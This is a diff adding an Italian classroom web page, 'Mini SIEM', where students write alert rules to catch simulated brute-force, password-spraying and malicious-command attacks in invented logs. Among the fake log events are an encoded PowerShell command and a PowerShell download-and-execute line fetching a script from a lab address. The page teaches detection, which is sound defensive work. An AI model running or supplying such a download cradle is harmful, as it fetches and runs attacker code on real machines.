@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="it"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Cyber Lab: Mini SIEM (4TI)</title>
+<style>
+*{box-sizing:border-box}body{font-family:system-ui,Arial,sans-serif;margin:0;background:#0f172a;color:#e2e8f0;font-size:16px}
+header{padding:14px 18px;background:#1e293b;border-bottom:3px solid #38bdf8}h1{margin:0;font-size:21px}.v{color:#94a3b8;font-size:12px}
+main{max-width:1100px;margin:auto;padding:14px}.card{background:#1e293b;border-radius:10px;padding:14px;margin:12px 0}
+.steps{display:flex;gap:8px;flex-wrap:wrap}.step{padding:8px 12px;border-radius:8px;background:#334155;cursor:pointer;font-weight:bold}
+.step.on{background:#38bdf8;color:#0f172a}.step.ok{outline:2px solid #22c55e}
+label{display:inline-block;margin:4px 10px 4px 0;font-size:14px;color:#cbd5e1}select,input{font-size:15px;padding:5px;border-radius:6px;border:1px solid #475569;background:#0f172a;color:#e2e8f0}
+input[type=number]{width:70px}input[type=text]{width:190px}
+button{font-size:15px;padding:9px 14px;border:0;border-radius:8px;background:#38bdf8;color:#0f172a;font-weight:bold;cursor:pointer;margin:4px 6px 4px 0}
+button.sec{background:#475569;color:#e2e8f0}button.big{background:#22c55e;font-size:17px}
+.rule{border:1px solid #475569;border-radius:8px;padding:8px;margin:8px 0}.log{max-height:340px;overflow:auto;font-family:ui-monospace,Consolas,monospace;font-size:12.5px;background:#020617;border-radius:8px}
+.log div{padding:2px 8px;white-space:nowrap}.log .a{background:#7f1d1d}.log .f{background:#78350f}.log .h{background:#14532d}
+.res{font-size:17px}.good{color:#4ade80}.bad{color:#f87171}.warn{color:#fbbf24}small{color:#94a3b8}
+.bar{height:10px;background:#334155;border-radius:6px;overflow:hidden}.bar i{display:block;height:100%;background:#22c55e}
+.grid{display:grid;grid-template-columns:1fr 1fr;gap:12px}@media(max-width:800px){.grid{grid-template-columns:1fr}}
+</style></head><body>
+<header><h1>Cyber Lab · Mini SIEM</h1><div class="v">Versione 0.1 · 4TI · tutto finto: nomi, indirizzi e log sono inventati e non si collega a nessuna rete vera</div></header>
+<main>
+<div class="card"><b>Il tuo lavoro:</b> sei il difensore. Qui sotto scorrono i log di una rete finta (lab.local). In mezzo c'è un attacco finto. Scrivi regole di allarme che lo scoprono <b>senza</b> far suonare l'allarme sul lavoro normale. <small>Missioni superate: <span id="np">0</span>/3</small>
+<div class="bar"><i id="barra" style="width:0"></i></div></div>
+<div class="steps" id="steps"></div>
+<div class="card" id="miss"></div>
+<div class="grid">
+<div class="card"><b>1. Le tue regole</b> <small>(massimo 4)</small><div id="regole"></div>
+<button class="sec" onclick="aggiungi()">+ Aggiungi regola</button><button class="big" onclick="esegui()">▶ Prova le regole</button></div>
+<div class="card"><b>2. Risultato</b><div id="ris" class="res">Premi «Prova le regole».</div></div></div>
+<div class="card"><b>I log</b> <small>(rosso = attacco, arancione = falso allarme, verde = allarme giusto: si colorano dopo la prova)</small>
+<div><label>Cerca <input type="text" id="cerca" oninput="mostra()" placeholder="es. 10.20.5.77 o admin"></label></div>
+<div class="log" id="log"></div></div>
+<div class="card" id="fine" style="display:none"></div>
+</main>
+<script>
+// generatore con seme: stessi log per tutti
+function rnd(s){return function(){s|=0;s=s+0x6D2B79F5|0;let t=Math.imul(s^s>>>15,1|s);t=t+Math.imul(t^t>>>7,61|t)^t;return((t^t>>>14)>>>0)/4294967296}}
+const UTENTI=["anna","bruno","carla","dario","elena","fabio","giulia","hugo","irene","luca","marta","nino","olga","paolo","rita","sara","tino","ugo","vera","zeno"];
+const HOST=["srv-odoo","srv-ad","pc-uff1","pc-uff2","pc-mag1"];
+function ip(r,a){return "10.20."+a+"."+(10+Math.floor(r()*200))}
+function fmt(t){const m=Math.floor(t/60),s=t%60;return String(9+Math.floor(m/60)).padStart(2,"0")+":"+String(m%60).padStart(2,"0")+":"+String(s).padStart(2,"0")}
+const MISSIONI=[
+{nome:"1 · Troppi tentativi",storia:"Il server srv-odoo accetta accessi da rete. Qualcuno prova a indovinare una password a forza di tentativi. Attenzione: anche i colleghi sbagliano la password ogni tanto.",
+ consiglio:"Conta gli eventi «accesso fallito» per indirizzo sorgente in pochi minuti. Quanti errori fa un collega onesto? Quanti ne fa uno che prova a forza?",
+ gen(r){const E=[];for(let i=0;i<70;i++){const t=Math.floor(r()*1800);const u=UTENTI[Math.floor(r()*20)];const a=ip(r,1+Math.floor(r()*3));E.push({t,tipo:"accesso_ok",u,src:a,host:"srv-odoo",d:"login ok"});if(r()<.35)for(let k=0;k<1+Math.floor(r()*3);k++)E.push({t:t-5-k*7,tipo:"accesso_fallito",u,src:a,host:"srv-odoo",d:"password errata"})}
+  const A="10.20.5.77",s0=800;for(let k=0;k<45;k++)E.push({t:s0+k*2,tipo:"accesso_fallito",u:"admin",src:A,host:"srv-odoo",d:"password errata",atk:1});E.push({t:s0+95,tipo:"accesso_ok",u:"admin",src:A,host:"srv-odoo",d:"login ok",atk:1});return E}},
+{nome:"2 · Una password per tanti utenti",storia:"Questa volta l'attaccante non insiste su un utente: prova una sola password comune su molti utenti, piano piano, per non essere notato. In ufficio, il lunedì mattina, molti colleghi sbagliano dallo stesso PC condiviso.",
+ consiglio:"Un solo errore per utente, ma da UN solo indirizzo: cambia il «conto» in «utenti diversi» e raggruppa per indirizzo sorgente. Attenzione al PC dell'ufficio (10.20.1.x).",
+ gen(r){const E=[];for(let i=0;i<60;i++){const t=Math.floor(r()*1800);const u=UTENTI[Math.floor(r()*20)];E.push({t,tipo:"accesso_ok",u,src:ip(r,2),host:"srv-ad",d:"login ok"})}
+  for(let k=0;k<9;k++)E.push({t:300+k*30+Math.floor(r()*10),tipo:"accesso_fallito",u:UTENTI[k+3],src:"10.20.1.15",host:"srv-ad",d:"password errata"});
+  for(let k=0;k<20;k++)E.push({t:900+k*25,tipo:"accesso_fallito",u:UTENTI[k],src:"10.20.9.41",host:"srv-ad",d:"password errata",atk:1});E.push({t:1420,tipo:"accesso_ok",u:UTENTI[11],src:"10.20.9.41",host:"srv-ad",d:"login ok",atk:1});return E}},
+{nome:"3 · Un comando strano",storia:"L'attaccante è entrato su un PC. Ora lancia comandi. Gli amministratori usano powershell ogni giorno per cose normali: serve distinguere.",
+ consiglio:"Scegli l'evento «nuovo_processo» e nel campo «contiene» scrivi una parte del comando che solo un attaccante userebbe (guarda i log: cerca parole come enc, download, base64). Soglia 1.",
+ gen(r){const E=[];const ok=["powershell Get-Service","powershell Get-Process","powershell Update-Help","cmd /c ipconfig","notepad.exe","powershell Get-EventLog -Newest 20","chrome.exe","excel.exe"];
+  for(let i=0;i<70;i++)E.push({t:Math.floor(r()*1800),tipo:"nuovo_processo",u:UTENTI[Math.floor(r()*20)],src:ip(r,1),host:HOST[2+Math.floor(r()*3)],d:ok[Math.floor(r()*ok.length)]});
+  E.push({t:1100,tipo:"nuovo_processo",u:"marta",src:"10.20.1.88",host:"pc-uff2",d:"powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA...",atk:1});
+  E.push({t:1112,tipo:"nuovo_processo",u:"marta",src:"10.20.1.88",host:"pc-uff2",d:"powershell IEX (New-Object Net.WebClient).DownloadString('http://10.20.9.99/x.ps1')",atk:1});
+  E.push({t:1130,tipo:"nuovo_processo",u:"marta",src:"10.20.1.88",host:"pc-uff2",d:"cmd /c whoami /priv",atk:1});return E}}];
+let M=0,eventi=[],allarmi=[],regole=[],fatte=JSON.parse(localStorage.getItem("siem4ti")||"[0,0,0]");
+function inizia(n){M=n;const r=rnd(1000+n*77);eventi=MISSIONI[n].gen(r).sort((a,b)=>a.t-b.t);allarmi=[];regole=[];aggiungi();
+ document.getElementById("miss").innerHTML="<b>"+MISSIONI[n].nome+"</b><p>"+MISSIONI[n].storia+"</p><details><summary>Suggerimento</summary><p>"+MISSIONI[n].consiglio+"</p></details>";
+ document.getElementById("ris").innerHTML="Premi «Prova le regole».";document.getElementById("fine").style.display="none";disegna()}
+function disegna(){const s=document.getElementById("steps");s.innerHTML="";MISSIONI.forEach((m,i)=>{const d=document.createElement("div");d.className="step"+(i==M?" on":"")+(fatte[i]?" ok":"");d.textContent=(fatte[i]?"✓ ":"")+m.nome;d.onclick=()=>inizia(i);s.appendChild(d)});
+ const n=fatte.filter(Boolean).length;document.getElementById("np").textContent=n;document.getElementById("barra").style.width=(n*100/3)+"%";mostra()}
+function aggiungi(){if(regole.length>=4)return;regole.push({tipo:"accesso_fallito",cont:"",per:"src",met:"conta",soglia:5,fin:5});rendiRegole()}
+function togli(i){regole.splice(i,1);if(!regole.length)aggiungi();else rendiRegole()}
+function rendiRegole(){const c=document.getElementById("regole");c.innerHTML="";regole.forEach((g,i)=>{const d=document.createElement("div");d.className="rule";
+ d.innerHTML='<label>Evento <select data-k="tipo"><option value="accesso_fallito">accesso_fallito</option><option value="accesso_ok">accesso_ok</option><option value="nuovo_processo">nuovo_processo</option></select></label>'+
+ '<label>Il testo contiene <input type="text" data-k="cont" placeholder="(facoltativo)"></label><br>'+
+ '<label>Raggruppa per <select data-k="per"><option value="src">indirizzo sorgente</option><option value="u">utente</option><option value="host">computer</option></select></label>'+
+ '<label>Conta <select data-k="met"><option value="conta">gli eventi</option><option value="utenti">gli utenti diversi</option></select></label><br>'+
+ '<label>Allarme se arriva a <input type="number" min="1" max="200" data-k="soglia"></label><label>entro <input type="number" min="1" max="30" data-k="fin"> minuti</label>'+
+ '<button class="sec" onclick="togli('+i+')">Togli</button>';
+ d.querySelectorAll("[data-k]").forEach(el=>{el.value=g[el.dataset.k];el.onchange=()=>{g[el.dataset.k]=el.type=="number"?+el.value:el.value}});c.appendChild(d)})}
+function valuta(g){const ev=eventi.filter(e=>e.tipo==g.tipo&&(!g.cont||e.d.toLowerCase().includes(g.cont.toLowerCase())));const gr={};ev.forEach(e=>{(gr[e[g.per]]=gr[e[g.per]]||[]).push(e)});const out=[];
+ for(const k in gr){const L=gr[k];let j=0;for(let i=0;i<L.length;i++){while(L[i].t-L[j].t>g.fin*60)j++;const fin=L.slice(j,i+1);const v=g.met=="utenti"?new Set(fin.map(e=>e.u)).size:fin.length;if(v>=g.soglia){out.push({k,t:L[i].t,evs:fin});break}}}return out}
+function esegui(){allarmi=[];regole.forEach((g,i)=>valuta(g).forEach(a=>{a.r=i+1;a.vero=a.evs.some(e=>e.atk);allarmi.push(a)}));
+ const vere=allarmi.filter(a=>a.vero),falsi=allarmi.filter(a=>!a.vero);const att=eventi.filter(e=>e.atk);const inizio=att[0].t;
+ const trov=vere.length>0;let pt=trov?Math.max(40,100-15*falsi.length):0;const ok=trov&&falsi.length<=1;
+ let h='<p>'+(trov?'<span class="good">✓ Attacco scoperto</span> alle '+fmt(Math.min(...vere.map(a=>a.t)))+' ('+Math.max(0,Math.min(...vere.map(a=>a.t))-inizio)+' secondi dopo l\'inizio)':'<span class="bad">✗ Attacco NON scoperto</span>')+'</p>'+
+ '<p>Allarmi giusti: <b class="good">'+vere.length+'</b> · Falsi allarmi: <b class="'+(falsi.length>1?'bad':'warn')+'">'+falsi.length+'</b> · Punteggio: <b>'+pt+'</b>/100</p>';
+ if(!trov)h+='<p><small>Prova ad abbassare la soglia, cambiare il raggruppamento o il testo da cercare.</small></p>';
+ else if(falsi.length>1)h+='<p><small>Troppi falsi allarmi: in un lavoro vero chi guarda gli allarmi smette di crederti. Alza la soglia o stringi il testo.</small></p>';
+ if(falsi.length)h+='<p><small>Falsi allarmi su: '+falsi.map(a=>a.k).join(", ")+'</small></p>';
+ if(ok){fatte[M]=Math.max(fatte[M],pt);localStorage.setItem("siem4ti",JSON.stringify(fatte));h+='<p class="good"><b>Missione superata!</b></p>'+(M<2?'<button class="big" onclick="inizia('+(M+1)+')">Prossima missione →</button>':'')}
+ document.getElementById("ris").innerHTML=h;disegna();if(fatte.every(Boolean))finale()}
+function finale(){const f=document.getElementById("fine");f.style.display="block";f.innerHTML="<b>Tutte e tre le missioni superate!</b><p>Ultimo passo: scrivi su Documenti Google una pagina per ogni missione: <i>che regola hai scritto, quanti falsi allarmi hai avuto, cosa hai cambiato per toglierli</i>. Poi consegnala su Classroom.</p>"}
+function mostra(){const q=document.getElementById("cerca").value.toLowerCase();const L=document.getElementById("log");L.innerHTML="";
+ eventi.forEach(e=>{const t=fmt(e.t)+" "+e.host+" "+e.tipo+" utente="+e.u+" da="+e.src+" "+e.d;if(q&&!t.toLowerCase().includes(q))return;const d=document.createElement("div");
+ if(allarmi.length){const inA=allarmi.find(a=>a.evs.includes(e));if(inA)d.className=inA.vero?"h":"f";else if(e.atk)d.className="a"}
+ d.textContent=t;L.appendChild(d)})}
+inizia(0);
+</script></body></html>
